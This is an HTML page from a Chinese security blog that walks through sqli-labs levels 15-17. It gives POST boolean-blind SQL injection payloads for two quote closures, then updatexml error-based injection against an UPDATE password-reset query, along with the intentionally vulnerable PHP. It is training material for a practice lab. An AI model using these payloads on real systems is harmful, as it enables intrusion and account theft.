@@ -1,0 +1,741 @@
+<!DOCTYPE html>
+
+
+<html lang="zh-CN">
+  
+
+    <head>
+      <meta charset="utf-8" />
+        
+      <meta
+        name="viewport"
+        content="width=device-width, initial-scale=1, maximum-scale=1"
+      />
+      <title>sqli-labs靶场 Less 15-17 |  FENWU&#39;S BLOG</title>
+  <meta name="generator" content="hexo-theme-ayeria">
+      
+      <link rel="icon" type="image/svg+xml" href="/favicon.svg" />
+      
+      <link rel="preconnect" href="https://fonts.font.im" crossorigin />
+      <link rel="preconnect" href="https://fonts.gstatic.font.im" crossorigin />
+      <link rel="stylesheet" href="https://fonts.font.im/css2?family=Noto+Serif+SC:wght@400;700&family=Noto+Sans+SC:wght@300;400&display=swap" />
+      
+<link rel="stylesheet" href="/dist/main.css">
+
+      
+<link rel="stylesheet" href="/css/fonts/remixicon.css">
+
+      
+<link rel="stylesheet" href="/css/ayeria-layout.css">
+
+      
+<link rel="stylesheet" href="/css/custom.css">
+
+      
+      <script src="https://cdn.staticfile.org/pace/1.2.4/pace.min.js"></script>
+       
+ 
+
+      
+
+      <!-- mermaid -->
+      
+      <script src="https://cdn.staticfile.org/mermaid/8.14.0/mermaid.min.js"></script>
+      
+      
+    </head>
+
+
+<body class="darkmode">
+  <script>
+    if (localStorage.getItem('darkmode') === '0') {
+      document.body.classList.remove('darkmode');
+    }
+  </script>
+  <div id="app">
+    
+    
+    <main class="content on">
+      <section class="outer">
+  <article
+  id="post-sqli-labs靶场-Less15-17"
+  class="article article-type-post"
+  itemscope
+  itemprop="blogPost"
+  data-scroll-reveal
+>
+  <div class="article-inner">
+    
+    <header class="article-header">
+       
+<h1 class="article-title sea-center" style="border-left:0" itemprop="name">
+  sqli-labs靶场 Less 15-17
+</h1>
+ 
+
+      
+    </header>
+    
+
+    
+    <div class="article-meta">
+      <a href="/2026/12/07/sqli-labs%E9%9D%B6%E5%9C%BA-Less15-17/" class="article-date">
+  <time datetime="2026-12-07T09:00:00.000Z" itemprop="datePublished">2026-12-07</time>
+</a>
+      
+  <div class="article-category">
+    <a class="article-category-link" href="/categories/%E9%9D%B6%E5%9C%BA/">靶场</a>
+  </div>
+
+      
+        
+<div class="word_count">
+    <span class="post-time">
+        <span class="post-meta-item-icon">
+            <i class="ri-quill-pen-line"></i>
+            <span class="post-meta-item-text"> 字数统计:</span>
+            <span class="post-count">2.3k</span>
+        </span>
+    </span>
+
+    <span class="post-time">
+        &nbsp; | &nbsp;
+        <span class="post-meta-item-icon">
+            <i class="ri-book-open-line"></i>
+            <span class="post-meta-item-text"> 阅读时长≈</span>
+            <span class="post-count">9 分钟</span>
+        </span>
+    </span>
+</div>
+
+      
+    </div>
+    
+
+    
+      
+    <div class="tocbot"></div>
+
+
+
+
+
+    
+
+    
+    <div class="article-entry" itemprop="articleBody">
+      
+      
+
+
+      
+        <h1 id="前言"><a href="#前言" class="headerlink" title="前言"></a>前言</h1><p>&emsp;&emsp;上一篇讲了 Less 8-14：布尔盲注、时间盲注轮番上阵，Less 11 开始场景搬到登录表单，POST 注入的几种闭合符号也全过了一遍。这一篇继续往下走，Less 15-17 同样都在登录表单上做文章，但考察的东西不太一样：</p>
+<ul>
+<li><strong>Less 15、16：</strong> 后端把报错和回显全堵死了，登录成功失败各一张图，逼你在 POST 场景下布尔盲注，闭合符号再变一变。</li>
+<li><strong>Less 17：</strong> 情况突变——它不再是登录查询，而是一个<strong>修改密码</strong>的 <code>UPDATE</code> 语句，而且用户名参数被做了严格过滤，注入点只剩密码框。这一关是报错注入的专属练习场。</li>
+</ul>
+<span id="more"></span>
+<hr>
+<h1 id="Less-15（POST-布尔盲注）"><a href="#Less-15（POST-布尔盲注）" class="headerlink" title="Less 15（POST 布尔盲注）"></a>Less 15（POST 布尔盲注）</h1><h2 id="一、页面只剩两张图"><a href="#一、页面只剩两张图" class="headerlink" title="一、页面只剩两张图"></a>一、页面只剩两张图</h2><p>&emsp;&emsp;打开第十五关，还是熟悉的登录表单：<code>Username</code> + <code>Password</code> + <code>Submit</code>。</p>
+<p>&emsp;&emsp;随便输入一个账号密码提交，登录失败；再试试 <code>admin&#39;-- aaa</code> 这种上一关的绕过姿势，你会发现——<strong>登录失败不显示错误信息，登录成功也不回显用户名密码</strong>，页面只有”一张成功图”和”一张失败图”两种状态。后端 SQL 和 Less 11 一样：</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="variable">$sql</span> = <span class="string">&quot;SELECT * FROM users WHERE username=&#x27;<span class="subst">$uname</span>&#x27; AND password=&#x27;<span class="subst">$passwd</span>&#x27;&quot;</span>;</span><br></pre></td></tr></table></figure>
+
+<p>&emsp;&emsp;但它把 <code>mysql_error()</code> 和回显位全砍了，两条近道都没了：</p>
+<ul>
+<li><strong>没有回显位</strong> → <code>union select</code> 用不上；</li>
+<li><strong>不打印报错</strong> → <code>updatexml()</code> 报错注入带不出数据。</li>
+</ul>
+<p>&emsp;&emsp;剩下的唯一突破口：<strong>页面有”成功&#x2F;失败”两种状态，布尔盲注依然可用。</strong></p>
+<h2 id="二、确认闭合方式"><a href="#二、确认闭合方式" class="headerlink" title="二、确认闭合方式"></a>二、确认闭合方式</h2><p>&emsp;&emsp;老办法，在 <code>uname</code> 里填一真一假两组 payload，密码随便：</p>
+<ul>
+<li><code>admin&#39; and 1=1 -- aaa</code> —— 页面显示登录成功图</li>
+<li><code>admin&#39; and 1=2 -- aaa</code> —— 页面显示登录失败图</li>
+</ul>
+<p>&emsp;&emsp;<img src="/./images/ctf/sqlilabs/15.1.png" alt="admin&#39; and 1&#x3D;1 -- aaa"><br>&emsp;</p>
+<p>&emsp;&emsp;<img src="/./images/ctf/sqlilabs/15.2.png" alt="admin&#39; and 1&#x3D;2 -- aaa"></p>
+<p>&emsp;&emsp;一真一假，说明是<strong>单引号闭合的 POST 字符型注入</strong>，payload 确实被执行了。原理和 Less 11 的绕过一样：拼进 SQL 后 <code>AND password=...</code> 被注释掉。查询能不能查到记录完全由 <code>and</code> 后面的条件决定——条件为真查到 <code>admin</code>，页面成功；条件为假查不到任何东西，页面失败。</p>
+<h2 id="三、按顺序把数据问出来"><a href="#三、按顺序把数据问出来" class="headerlink" title="三、按顺序把数据问出来"></a>三、按顺序把数据问出来</h2><p>&emsp;&emsp;流程和 Less 5、Less 13 完全一样：<strong>长度 → 逐字符，库名 → 表名 → 列名 → 数据</strong>，只是壳换成了 POST 表单。</p>
+<h3 id="第一步：查库名长度"><a href="#第一步：查库名长度" class="headerlink" title="第一步：查库名长度"></a>第一步：查库名长度</h3><p>&emsp;&emsp;在 <code>uname</code> 里填：<code>admin&#39; and length(database())=8 -- aaa</code></p>
+<p>&emsp;&emsp;显示成功图，说明库名长度是 8；改成 9 就变失败图。二分几次锁定长度。</p>
+<p>&emsp;&emsp;<img src="/./images/ctf/sqlilabs/15.3.png" alt="admin&#39; and length(database())&#x3D;8 -- aaa"></p>
+<h3 id="第二步：逐字符问库名"><a href="#第二步：逐字符问库名" class="headerlink" title="第二步：逐字符问库名"></a>第二步：逐字符问库名</h3><p>&emsp;&emsp;<code>admin&#39; and ascii(substr(database(),1,1))&gt;100 -- aaa</code></p>
+<p>&emsp;&emsp;显示成功图，说明第一位 ASCII 大于 100，继续二分，七次左右锁定一个字符。八位问完，拼出 <code>security</code>。</p>
+<h3 id="第三步：查表名"><a href="#第三步：查表名" class="headerlink" title="第三步：查表名"></a>第三步：查表名</h3><ul>
+<li><strong>第一个表的长度：</strong> <code>admin&#39; and (select length(table_name) from information_schema.tables where table_schema=database() limit 0,1)=6 -- aaa</code><br>&emsp;</li>
+<li><strong>第一个表的首字符：</strong> <code>admin&#39; and ascii(substr((select table_name from information_schema.tables where table_schema=database() limit 0,1),1,1))=101 -- aaa</code></li>
+</ul>
+<p>&emsp;&emsp;改 <code>limit 1,1</code>、<code>limit 2,1</code>……把 <code>emails</code>、<code>referers</code>、<code>uagents</code>、<code>users</code> 逐个问出来。</p>
+<h3 id="第四步：查列名与数据"><a href="#第四步：查列名与数据" class="headerlink" title="第四步：查列名与数据"></a>第四步：查列名与数据</h3><ul>
+<li><strong>查列名长度：</strong> <code>admin&#39; and (select length(column_name) from information_schema.columns where table_schema=database() and table_name=&#39;users&#39; limit 0,1)=2 -- aaa</code><br>&emsp;</li>
+<li><strong>查第一个数据的字符：</strong> <code>admin&#39; and ascii(substr((select username from users limit 0,1),1,1))=68 -- aaa</code></li>
+</ul>
+<p>&emsp;&emsp;逐位问完拿到 <code>Dumb</code>、<code>Dumb</code>，和之前关卡互相印证。</p>
+<ul>
+<li>注：<code>and sleep(3)</code> 在这一关同样能执行，所以<strong>时间盲注</strong>也是备选方案——但布尔盲注响应快得多，能二选一时永远优先布尔。</li>
+</ul>
+<hr>
+<h1 id="Less-16（POST-布尔盲注，-闭合）"><a href="#Less-16（POST-布尔盲注，-闭合）" class="headerlink" title="Less 16（POST 布尔盲注，&quot;) 闭合）"></a>Less 16（POST 布尔盲注，<code>&quot;)</code> 闭合）</h1><p>&emsp;&emsp;第十六关是第十五关的兄弟，后端 SQL 是：</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="variable">$sql</span> = <span class="string">&quot;SELECT * FROM users WHERE username=(\&quot;<span class="subst">$uname</span>\&quot;) AND password=(\&quot;<span class="subst">$passwd</span>\&quot;)&quot;</span>;</span><br></pre></td></tr></table></figure>
+
+<p>&emsp;<br>&emsp;&emsp;<strong>闭合符号变成了 <code>&quot;)</code></strong>，页面表现和 Less 15 一模一样：成功失败各一张图，无回显、无报错。</p>
+<h2 id="一、验证闭合"><a href="#一、验证闭合" class="headerlink" title="一、验证闭合"></a>一、验证闭合</h2><p>&emsp;&emsp;在 <code>uname</code> 里一真一假各来一次：</p>
+<ul>
+<li><code>admin&quot;) and 1=1 -- aaa</code> —— 登录成功图</li>
+<li><code>admin&quot;) and 1=2 -- aaa</code> —— 登录失败图</li>
+</ul>
+<p>&emsp;&emsp;一真一假，确认 <code>&quot;)</code> 闭合成立。</p>
+<h2 id="二、套用-Less-15-的流程"><a href="#二、套用-Less-15-的流程" class="headerlink" title="二、套用 Less 15 的流程"></a>二、套用 Less 15 的流程</h2><p>&emsp;&emsp;思路一字不改，<strong>只需把所有 payload 前缀从 <code>&#39;</code> 换成 <code>&quot;)</code> 即可：</strong></p>
+<ul>
+<li>库名长度：<code>admin&quot;) and length(database())=8 -- aaa</code></li>
+<li>逐字符：<code>admin&quot;) and ascii(substr(database(),1,1))&gt;100 -- aaa</code></li>
+<li>表名：<code>admin&quot;) and (select length(table_name) from information_schema.tables where table_schema=database() limit 0,1)=6 -- aaa</code></li>
+<li>数据：<code>admin&quot;) and ascii(substr((select username from users limit 0,1),1,1))=68 -- aaa</code></li>
+</ul>
+<p>&emsp;<br>&emsp;&emsp;<img src="/./images/ctf/sqlilabs/16.png" alt="admin&quot;) and length(database())&#x3D;8 -- aaa"><br>&emsp;</p>
+<ul>
+<li>注：Less 13、15、16 放在一起看——同样的 POST 登录，Less 13 有报错输出走报错注入，Less 15 只剩布尔盲注，Less 16 换个闭合符号再复习一遍。靶场的套路就是：<strong>把所有退路一条条堵死，再换个姿势让你重新走一遍还能走通的那条。</strong></li>
+</ul>
+<hr>
+<h1 id="Less-17（UPDATE-注入-报错注入）"><a href="#Less-17（UPDATE-注入-报错注入）" class="headerlink" title="Less 17（UPDATE 注入 + 报错注入）"></a>Less 17（UPDATE 注入 + 报错注入）</h1><h2 id="一、这一关不是登录，是改密码"><a href="#一、这一关不是登录，是改密码" class="headerlink" title="一、这一关不是登录，是改密码"></a>一、这一关不是登录，是改密码</h2><p>&emsp;&emsp;第十七关的页面很有意思：表单上方写着 <code>Please input your name and reset your password</code>——<strong>这不是登录框，是重置密码框</strong>。提交后输入正确的用户名和密码，页面会显示修改后的新密码。</p>
+<p>&emsp;<br>&emsp;&emsp;<img src="/./images/ctf/sqlilabs/17.1.png" alt="Less17"><br>&emsp;</p>
+<p>&emsp;&emsp;先看后端代码，这一关有两个关键点：</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line"><span class="function"><span class="keyword">function</span> <span class="title">check_input</span>(<span class="params"><span class="variable">$value</span></span>) </span>&#123;</span><br><span class="line">    <span class="comment">// 去空格、截断 15 字符、stripslashes、mysql_real_escape_string ……</span></span><br><span class="line">&#125;</span><br><span class="line"><span class="variable">$uname</span> = <span class="title function_ invoke__">check_input</span>(<span class="variable">$_POST</span>[<span class="string">&#x27;uname&#x27;</span>]);   <span class="comment">// 用户名：严格过滤</span></span><br><span class="line"><span class="variable">$passwd</span> = <span class="variable">$_POST</span>[<span class="string">&#x27;passwd&#x27;</span>];              <span class="comment">// 密码：原样拼接进 SQL！</span></span><br><span class="line"><span class="variable">$sql</span> = <span class="string">&quot;UPDATE users SET password=&#x27;<span class="subst">$passwd</span>&#x27; WHERE username=&#x27;<span class="subst">$uname</span>&#x27;&quot;</span>;</span><br></pre></td></tr></table></figure>
+
+<p>&emsp;&emsp;两个关键点：</p>
+<ol>
+<li><strong><code>uname</code> 被 <code>check_input()</code> 层层过滤</strong>（去空格、转义引号、只允许合法字符），在用户名框注入基本没戏；</li>
+<li><strong><code>passwd</code> 不过滤、直接拼进 <code>UPDATE</code> 语句——注入点只剩密码框。</strong></li>
+</ol>
+<p>&emsp;&emsp;所以这一关的正确姿势是：<strong>用户名填一个真实存在的账号（如 <code>admin</code>），payload 全写在密码框里。</strong></p>
+<h2 id="二、为什么只能报错注入？"><a href="#二、为什么只能报错注入？" class="headerlink" title="二、为什么只能报错注入？"></a>二、为什么只能报错注入？</h2><p>&emsp;&emsp;<code>UPDATE</code> 语句不会把查询结果回显到页面，<code>union select</code> 直接出局；页面也没有真假两种状态，布尔盲注也出局。但运气不错——<strong>它打印 <code>mysql_error()</code></strong>，报错注入这条近道畅通。</p>
+<p>&emsp;&emsp;先验证注入点存在，在密码框里填（用户名填 <code>admin</code>）：</p>
+<p>&emsp;&emsp;<code>1&#39; and updatexml(1,concat(0x7e,(select database()),0x7e),1)#</code></p>
+<p>&emsp;&emsp;拼接后的 SQL 变成：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">UPDATE</span> users <span class="keyword">SET</span> password<span class="operator">=</span><span class="string">&#x27;1&#x27;</span> <span class="keyword">and</span> updatexml(<span class="number">1</span>,concat(<span class="number">0x7e</span>,(<span class="keyword">select</span> database()),<span class="number">0x7e</span>),<span class="number">1</span>)# <span class="string">&#x27; WHERE username=&#x27;</span>admin<span class="string">&#x27;</span></span><br></pre></td></tr></table></figure>
+
+<p>&emsp;&emsp;数据库执行时 <code>updatexml()</code> 因 <code>0x7e</code>（<code>~</code> 符号）触发的非法 XML 路径报错，把 <code>concat</code> 里的子查询结果<strong>塞进了报错信息</strong>，页面回显：</p>
+<p>&emsp;&emsp;<code>XPATH syntax error: &#39;~security~&#39;</code></p>
+<p>&emsp;<br>&emsp;&emsp;<img src="/./images/ctf/sqlilabs/17.2.png" alt="1&#39; and updatexml(1,concat(0x7e,(select database()),0x7e),1)#"><br>&emsp;</p>
+<ul>
+<li>注：这里注释符用 <code>#</code> 而不是 <code>--</code>，两者在 MySQL 里都行，注意 <code>--</code> 后面要跟一个空格或直接用 <code>-- aaa</code> 的写法；<code>#</code> 则什么都不用带，写起来更顺手。</li>
+</ul>
+<h2 id="三、按顺序取数据"><a href="#三、按顺序取数据" class="headerlink" title="三、按顺序取数据"></a>三、按顺序取数据</h2><p>&emsp;&emsp;套路和 Less 13、14 一样，换壳不换芯：</p>
+<p><strong>查表名：</strong></p>
+<p>&emsp;&emsp;<code>admin</code> + <code>1&#39; and updatexml(1,concat(0x7e,(select table_name from information_schema.tables where table_schema=database() limit 0,1),0x7e),1)#</code></p>
+<p>&emsp;<br>&emsp;&emsp;<img src="/./images/ctf/sqlilabs/17.3.png" alt="查第一个表名"><br>&emsp;</p>
+<p><strong>查列名：</strong></p>
+<p>&emsp;&emsp;<code>1&#39; and updatexml(1,concat(0x7e,(select column_name from information_schema.columns where table_name=&#39;users&#39; limit 0,1),0x7e),1)#</code></p>
+<p><strong>查用户名和密码：</strong></p>
+<p>&emsp;&emsp;<code>1&#39; and updatexml(1,concat(0x7e,(select username from users),0x7e),1)#</code></p>
+<p>&emsp;</p>
+<ul>
+<li><strong>&#x26a0; 注意：</strong> 报错信息有约 32 字符的长度上限，<code>group_concat</code> 拼出来的长结果会被截断。两个解决办法：一是像 Less 14 那样用 <code>limit 0,1</code>、<code>limit 1,1</code> 逐条取；二是用 <code>substr()</code> 分段接力，比如先 <code>concat(0x7e,substr((...),1,30))</code>，再改起点 <code>substr(...,31,30)</code>。<br>&emsp;</li>
+<li>另一个现象：这一关注入成功后，<strong><code>admin</code> 的密码真的会被改掉</strong>（比如改成 <code>1</code>）。<code>UPDATE</code> 语句毕竟是真执行了的，靶场里记得测完把密码改回去，不然后面关卡登录不上 <code>admin</code> 可别奇怪。</li>
+</ul>
+<hr>
+<h1 id="小结"><a href="#小结" class="headerlink" title="小结"></a>小结</h1><ol>
+<li><strong>Less 15、16 是 POST 场景下的布尔盲注</strong>：无回显、无报错，只剩”成功图&#x2F;失败图”两种状态。判断思路不变——先一真一假试闭合，再套”长度 → 逐字符”的老流程，Less 16 只是换了个 <code>&quot;)</code> 闭合。</li>
+<li><strong>Less 17 换了个赛道</strong>：注入场景从 <code>SELECT</code> 变成 <code>UPDATE</code>。<code>uname</code> 被严格过滤，<code>passwd</code> 直接拼接——<strong>注入点找哪个参数，取决于哪个参数没被过滤</strong>，别只盯着用户名框。</li>
+<li><strong>Less 17 的 <code>UPDATE</code> 场景</strong>：没有回显位、没有真假状态，<code>union</code> 和布尔都出局，只能选择报错注入，前提依然是 <code>mysql_error()</code> 被打印。</li>
+<li><strong>闭合&#x2F;注释符细节</strong>：<code>&#39;</code>、<code>&quot;</code>、<code>&#39;)</code>、<code>&quot;)</code> 全试一遍再下结论；注释符 <code>#</code> 和 <code>--</code>（记得带空格）都能用。</li>
+<li><strong>风险提醒</strong>：<code>UPDATE</code> 注入是真的会更新数据库的，payload 里不要随手写 <code>password=&#39;&#39;</code> 这类清空语句；靶场里测完记得还原数据，养成”不破坏环境”的好习惯——实战里这可是要负法律责任的。</li>
+</ol>
+<p>&emsp;</p>
+<ul>
+<li>本篇博客借助了AI技术，并在其基础上进行了人工审查和修改，事实证明AI确实能很好的帮助你写博客，节约时间。</li>
+</ul>
+
+      
+
+      <!-- reward -->
+      
+    </div>
+    
+
+    <!-- copyright -->
+    
+
+    <footer class="article-footer">
+      
+        
+<div class="share-btn">
+      <span class="share-sns share-outer">
+        <i class="ri-share-forward-line"></i>
+        分享
+      </span>
+      <div class="share-wrap">
+        <i class="arrow"></i>
+        <div class="share-icons">
+          
+          <a class="weibo share-sns" href="javascript:;" data-type="weibo">
+            <i class="ri-weibo-fill"></i>
+          </a>
+          <a class="weixin share-sns wxFab" href="javascript:;" data-type="weixin">
+            <i class="ri-wechat-fill"></i>
+          </a>
+          <a class="qq share-sns" href="javascript:;" data-type="qq">
+            <i class="ri-qq-fill"></i>
+          </a>
+          <a class="douban share-sns" href="javascript:;" data-type="douban">
+            <i class="ri-douban-line"></i>
+          </a>
+          <!-- <a class="qzone share-sns" href="javascript:;" data-type="qzone">
+            <i class="icon icon-qzone"></i>
+          </a> -->
+          
+          <a class="facebook share-sns" href="javascript:;" data-type="facebook">
+            <i class="ri-facebook-circle-fill"></i>
+          </a>
+          <a class="twitter share-sns" href="javascript:;" data-type="twitter">
+            <i class="ri-twitter-fill"></i>
+          </a>
+          <a class="google share-sns" href="javascript:;" data-type="google">
+            <i class="ri-google-fill"></i>
+          </a>
+        </div>
+      </div>
+</div>
+
+<div class="wx-share-modal">
+  <div class="wx-modal-close">
+    <i class="ri-close-line"></i>
+  </div>
+  <p class="wx-modal-caption">扫一扫，分享到微信</p>
+  <div class="wx-qrcode-frame">
+    <img class="wx-qrcode-img" src="" data-url="//api.qrserver.com/v1/create-qr-code/?size=150x150&data=http%3A%2F%2Fexample.com%2F2026%2F12%2F07%2Fsqli-labs%25E9%259D%25B6%25E5%259C%25BA-Less15-17%2F" alt="微信分享二维码">
+  </div>
+</div>
+
+<div id="share-mask"></div>
+
+      
+      
+  <ul class="article-tag-list" itemprop="keywords"><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/sql/" rel="tag">sql</a></li><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/sqlilabs/" rel="tag">sqlilabs</a></li><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/%E9%9D%B6%E5%9C%BA/" rel="tag">靶场</a></li></ul>
+
+    </footer>
+  </div>
+
+  
+    
+  <nav class="article-nav">
+    
+    
+      <a href="/2026/12/06/sqli-labs%E9%9D%B6%E5%9C%BA-Less8-14/" class="article-nav-link">
+        <strong class="article-nav-caption">下一篇</strong>
+        <div class="article-nav-title">sqli-labs靶场 Less 8-14</div>
+      </a>
+    
+  </nav>
+
+
+  
+
+  
+
+  <!-- [2026-03] 评论系统已从 Gitalk/Twikoo 迁移至 giscus，详见 doc/audit-report.md #1 #9 -->
+
+  
+    
+
+  
+</article>
+
+</section>
+      <footer class="footer">
+  <div class="outer">
+    <ul>
+      <li>
+        Copyrights &copy;
+        2026
+        <i class="ri-heart-fill heart_icon"></i> fenwu
+      </li>
+    </ul>
+    <ul>
+      <li>
+        
+      </li>
+    </ul>
+    <ul>
+      <li>
+        
+        
+        <span>
+  <span><i class="ri-user-3-fill"></i>访问人数:<span id="busuanzi_value_site_uv"></span></span>
+  <span class="division">|</span>
+  <span><i class="ri-eye-fill"></i>浏览次数:<span id="busuanzi_value_page_pv"></span></span>
+</span>
+        
+      </li>
+    </ul>
+    <ul>
+      
+    </ul>
+    <ul>
+      
+    </ul>
+    <ul>
+      <li>
+        <!-- cnzz统计 -->
+        
+      </li>
+    </ul>
+    <!-- 随机句子模块 -->
+    
+  </div>
+</footer>    
+    </main>
+    <div class="float_btns">
+      <div class="float-btn totop" id="totop">
+  <i class="ri-arrow-up-line"></i>
+</div>
+
+<div class="float-btn todark" id="todark">
+  <i class="ri-moon-line"></i>
+</div>
+
+    </div>
+    <aside class="sidebar on">
+      <button class="float-btn navbar-toggle"></button>
+<nav class="navbar">
+  
+  <div class="logo">
+    <a href="/"><img src="/favicon.svg" alt="FENWU&#39;S BLOG"></a>
+  </div>
+  
+  <ul class="nav nav-main">
+    
+    <li class="nav-item">
+      <a class="nav-item-link"
+         href="/"
+         
+      >主页</a>
+    </li>
+    
+    <li class="nav-item">
+      <a class="nav-item-link"
+         href="/archives"
+         
+      >全部文章</a>
+    </li>
+    
+    <li class="nav-item">
+      <a class="nav-item-link"
+         href="/categories"
+         
+      >文章分类</a>
+    </li>
+    
+    <li class="nav-item">
+      <a class="nav-item-link"
+         href="/tags"
+         
+      >全部标签</a>
+    </li>
+    
+    <li class="nav-item">
+      <a class="nav-item-link"
+         href="/friends"
+         
+      >友情链接</a>
+    </li>
+    
+    <li class="nav-item">
+      <a class="nav-item-link"
+         href="/about"
+         
+      >关于本站</a>
+    </li>
+    
+  </ul>
+</nav>
+<nav class="navbar navbar-bottom">
+  <ul class="nav">
+    <li class="nav-item">
+      
+      
+    </li>
+  </ul>
+</nav>
+<div class="search-form-wrap">
+  <div class="local-search local-search-plugin">
+  <input type="search" id="local-search-input" class="local-search-input" placeholder="Search...">
+  <div id="local-search-result" class="local-search-result"></div>
+</div>
+</div>
+    </aside>
+    <div id="mask"></div>
+
+
+
+
+    
+<script src="/js/jquery-3.6.0.min.js"></script>
+
+
+<script src="/js/lazyload.min.js"></script>
+
+
+<!-- Tocbot -->
+
+  
+<script src="/js/tocbot.min.js"></script>
+
+  <script>
+    tocbot.init({
+      tocSelector: ".tocbot",
+      contentSelector: ".article-entry",
+      headingSelector: "h1, h2, h3, h4, h5, h6",
+      hasInnerContainers: true,
+      scrollSmooth: true,
+      scrollContainer: "main",
+      positionFixedSelector: ".tocbot",
+      positionFixedClass: "is-position-fixed",
+      fixedSidebarOffset: "auto",
+    });
+  </script>
+
+
+<script src="https://cdn.staticfile.org/jquery-modal/0.9.2/jquery.modal.min.js"></script>
+<link rel="stylesheet" href="https://cdn.staticfile.org/jquery-modal/0.9.2/jquery.modal.min.css" />
+<script src="https://cdn.staticfile.org/justifiedGallery/3.8.1/js/jquery.justifiedGallery.min.js"></script>
+
+
+<script src="/dist/main.js"></script>
+
+
+<!-- ImageViewer -->
+
+  <!-- Root element of PhotoSwipe. Must have class pswp. -->
+<div class="pswp" tabindex="-1" role="dialog" aria-hidden="true">
+
+    <!-- Background of PhotoSwipe. 
+         It's a separate element as animating opacity is faster than rgba(). -->
+    <div class="pswp__bg"></div>
+
+    <!-- Slides wrapper with overflow:hidden. -->
+    <div class="pswp__scroll-wrap">
+
+        <!-- Container that holds slides. 
+            PhotoSwipe keeps only 3 of them in the DOM to save memory.
+            Don't modify these 3 pswp__item elements, data is added later on. -->
+        <div class="pswp__container">
+            <div class="pswp__item"></div>
+            <div class="pswp__item"></div>
+            <div class="pswp__item"></div>
+        </div>
+
+        <!-- Default (PhotoSwipeUI_Default) interface on top of sliding area. Can be changed. -->
+        <div class="pswp__ui pswp__ui--hidden">
+
+            <div class="pswp__top-bar">
+
+                <!--  Controls are self-explanatory. Order can be changed. -->
+
+                <div class="pswp__counter"></div>
+
+                <button class="pswp__button pswp__button--close" title="Close (Esc)"></button>
+
+                <button class="pswp__button pswp__button--share" style="display:none" title="Share"></button>
+
+                <button class="pswp__button pswp__button--fs" title="Toggle fullscreen"></button>
+
+                <button class="pswp__button pswp__button--zoom" title="Zoom in/out"></button>
+
+                <!-- Preloader demo http://codepen.io/dimsemenov/pen/yyBWoR -->
+                <!-- element will get class pswp__preloader--active when preloader is running -->
+                <div class="pswp__preloader">
+                    <div class="pswp__preloader__icn">
+                        <div class="pswp__preloader__cut">
+                            <div class="pswp__preloader__donut"></div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+            <div class="pswp__share-modal pswp__share-modal--hidden pswp__single-tap">
+                <div class="pswp__share-tooltip"></div>
+            </div>
+
+            <button class="pswp__button pswp__button--arrow--left" title="Previous (arrow left)">
+            </button>
+
+            <button class="pswp__button pswp__button--arrow--right" title="Next (arrow right)">
+            </button>
+
+            <div class="pswp__caption">
+                <div class="pswp__caption__center"></div>
+            </div>
+
+        </div>
+
+    </div>
+
+</div>
+
+<link rel="stylesheet" href="https://cdn.staticfile.org/photoswipe/4.1.3/photoswipe.min.css">
+<link rel="stylesheet" href="https://cdn.staticfile.org/photoswipe/4.1.3/default-skin/default-skin.min.css">
+<script src="https://cdn.staticfile.org/photoswipe/4.1.3/photoswipe.min.js"></script>
+<script src="https://cdn.staticfile.org/photoswipe/4.1.3/photoswipe-ui-default.min.js"></script>
+
+<script>
+    function viewer_init() {
+        let pswpElement = document.querySelectorAll('.pswp')[0];
+        let $imgArr = document.querySelectorAll(('.article-entry img:not(.reward-img)'))
+
+        $imgArr.forEach(($em, i) => {
+            $em.onclick = () => {
+                // slider展开状态
+                // todo: 这样不好，后面改成状态
+                if (document.querySelector('.left-col.show')) return
+                let items = []
+                $imgArr.forEach(($em2, i2) => {
+                    let img = $em2.getAttribute('data-idx', i2)
+                    let src = $em2.getAttribute('data-target') || $em2.getAttribute('src')
+                    let title = $em2.getAttribute('alt')
+                    // 获得原图尺寸
+                    const image = new Image()
+                    image.src = src
+                    items.push({
+                        src: src,
+                        w: image.width || $em2.width,
+                        h: image.height || $em2.height,
+                        title: title
+                    })
+                })
+                var gallery = new PhotoSwipe(pswpElement, PhotoSwipeUI_Default, items, {
+                    index: parseInt(i)
+                });
+                gallery.init()
+            }
+        })
+    }
+    viewer_init()
+</script>
+
+
+<!-- MathJax -->
+
+  <script type="text/x-mathjax-config">
+  MathJax.Hub.Config({
+      tex2jax: {
+          inlineMath: [ ['$','$'], ["\\(","\\)"]  ],
+          processEscapes: true,
+          skipTags: ['script', 'noscript', 'style', 'textarea', 'pre', 'code']
+      }
+  });
+
+  MathJax.Hub.Queue(function() {
+      var all = MathJax.Hub.getAllJax(), i;
+      for(i=0; i < all.length; i += 1) {
+          all[i].SourceElement().parentNode.className += ' has-jax';
+      }
+  });
+</script>
+
+<script src="https://cdn.staticfile.org/mathjax/2.7.7/MathJax.js"></script>
+<script src="https://cdn.staticfile.org/mathjax/2.7.7/config/TeX-AMS-MML_HTMLorMML-full.js"></script>
+  <script>
+    var ayeriaConfig = {
+      mathjax: true,
+    };
+  </script>
+
+
+<!-- Katex -->
+
+
+<!-- busuanzi -->
+
+  
+<script src="/js/busuanzi-2.3.pure.min.js"></script>
+
+
+
+<!-- ClickLove -->
+
+
+<!-- ClickBoom1 -->
+
+
+<!-- ClickBoom2 -->
+
+
+<!-- CodeCopy -->
+
+  
+<link rel="stylesheet" href="/css/clipboard.css">
+
+  <script src="https://cdn.staticfile.org/clipboard.js/2.0.10/clipboard.min.js"></script>
+<script>
+  function wait(callback, seconds) {
+    var timelag = null;
+    timelag = window.setTimeout(callback, seconds);
+  }
+  !function (e, t, a) {
+    var initCopyCode = function(){
+      var copyHtml = '';
+      copyHtml += '<button class="btn-copy" data-clipboard-snippet="">';
+      copyHtml += '<i class="ri-file-copy-2-line"></i><span>COPY</span>';
+      copyHtml += '</button>';
+      $(".highlight .code pre").before(copyHtml);
+      $(".article pre code").before(copyHtml);
